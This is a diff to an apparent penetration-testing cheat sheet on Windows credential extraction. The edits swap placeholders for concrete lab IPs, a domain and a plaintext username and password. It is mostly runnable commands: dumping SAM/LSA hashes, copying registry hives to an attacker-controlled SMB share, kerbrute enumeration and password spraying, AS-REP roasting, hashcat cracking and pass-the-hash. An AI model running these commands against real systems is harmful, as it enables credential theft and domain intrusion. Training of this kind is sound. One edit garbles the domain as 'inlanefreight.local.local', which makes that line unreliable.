@@ -23,10 +23,10 @@ Systematically extract and crack Windows password hashes or plaintext credential
 
 ```bash
 # Remote hash dumping (requires valid creds)
-netexec smb <TARGET_IP> -u <user> -p <pass> --local-auth --sam --lsa
+netexec smb 172.16.5.25 -u forend -p Klmcargo2 --local-auth --sam --lsa
 
 # Kerberos username enumeration (stealthy)
-./kerbrute userenum -d <DOMAIN>.local usernames.txt --dc <DC_IP>
+./kerbrute userenum -d inlanefreight.local.local usernames.txt --dc 172.16.5.5
 ```
 
 ## Manual
@@ -92,8 +92,8 @@ reg.exe save hklm\security C:\temp\security.save
 
 # 2. Transfer to attacker machine (via Impacket SMB Server)
 # Attacker: sudo impacket-smbserver -smb2support CompData /tmp/
-move C:\temp\sam.save \\<ATTACKER_IP>\CompData
-move C:\temp\system.save \\<ATTACKER_IP>\CompData
+move C:\temp\sam.save \\172.16.5.200\CompData
+move C:\temp\system.save \\172.16.5.200\CompData
 ```
 
 ### EXTRACTION & CRACKING
@@ -164,13 +164,13 @@ C:\temp\lazagne.exe all -quiet -oN C:\temp\creds.txt
 ### EXPLOIT
 ```bash
 # 1. Username Enumeration (Safe, no lockouts)
-./kerbrute userenum -d domain.local usernames.txt --dc <DC_IP> -o valid_users.txt
+./kerbrute userenum -d domain.local usernames.txt --dc 172.16.5.5 -o valid_users.txt
 
 # 2. Password Spraying (Use cautiously, check lockout policy)
-./kerbrute passwordspray -d domain.local valid_users.txt "Welcome2024!" --dc <DC_IP>
+./kerbrute passwordspray -d domain.local valid_users.txt "Welcome2024!" --dc 172.16.5.5
 
 # 3. AS-REP Roasting (Capture hashes for offline cracking)
-./kerbrute userenum -d domain.local valid_users.txt --dc <DC_IP> --hash-file asrep_hashes.txt
+./kerbrute userenum -d domain.local valid_users.txt --dc 172.16.5.5 --hash-file asrep_hashes.txt
 hashcat -m 18200 asrep_hashes.txt /usr/share/wordlists/rockyou.txt
 ```
 
@@ -185,8 +185,8 @@ After extraction or cracking:
 hashcat -m 1000 nthashes.txt --show
 
 # Verify Pass-the-Hash access
-netexec smb <TARGET_IP> -u Administrator -H <NT_HASH>
-evil-winrm -i <TARGET_IP> -u Administrator -H <NT_HASH>
+netexec smb 172.16.5.25 -u Administrator -H <NT_HASH>
+evil-winrm -i 172.16.5.25 -u Administrator -H <NT_HASH>
 ```
 
 > [!SUCCESS]  
@@ -245,7 +245,7 @@ WINDOWS CREDENTIAL EXTRACTION
 | Crack NT Hash | `hashcat -m 1000 hashes.txt rockyou.txt` |
 | Crack DCC2 | `hashcat -m 2100 '$DCC2$10240#user#hash' rockyou.txt` |
 | List CredMan | `cmdkey /list` |
-| Kerbrute User Enum | `./kerbrute userenum -d domain.local users.txt --dc <IP>` |
+| Kerbrute User Enum | `./kerbrute userenum -d domain.local users.txt --dc 172.16.5.25` |
 | Kerbrute Spray | `./kerbrute passwordspray -d domain.local users.txt "Password123!"` |
 
 ---
